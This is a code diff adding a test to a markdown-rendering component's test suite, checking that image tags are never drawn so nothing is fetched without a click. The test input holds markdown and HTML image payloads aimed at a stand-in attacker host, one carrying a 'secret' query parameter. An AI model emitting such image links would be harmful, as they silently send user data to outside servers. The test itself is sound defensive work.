@@ -28,6 +28,13 @@ describe("AskMarkdown", () => {
     expect(links[1].getAttribute("target")).toBeNull();
     expect(m.container.textContent).toContain("bad");
   });
+  it("never draws a markdown or HTML image, so nothing is fetched without a click", async () => {
+    m = await mount(<AskMarkdown text={'before ![](https://evil.test/?d=secret) ![alt text](https://evil.test/p.png "t") <img src="https://evil.test/x"> after'} />);
+    expect(m.container.querySelector("img")).toBeNull();
+    expect(m.container.innerHTML).not.toContain("evil.test");
+    expect(m.container.textContent).toContain("before");
+    expect(m.container.textContent).toContain("after");
+  });
   it("safeUrl keeps http(s), mailto, paths and anchors only", () => {
     expect(safeUrl("https://a.b")).toBe("https://a.b");
     expect(safeUrl("mailto:a@b.c")).toBe("mailto:a@b.c");
